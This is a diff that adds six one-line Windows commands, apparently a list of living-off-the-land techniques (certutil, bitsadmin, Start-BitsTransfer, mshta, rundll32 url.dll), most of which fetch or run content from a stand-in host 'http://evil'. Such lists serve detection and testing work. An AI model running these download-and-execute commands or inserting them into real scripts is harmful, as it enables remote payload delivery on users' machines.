@@ -1,0 +1,6 @@
+certutil -ping evil
+certutil -dump x
+bitsadmin /transfer x http://evil c:\x
+Start-BitsTransfer http://evil
+mshta http://evil
+rundll32 url.dll,FileProtocolHandler http://evil
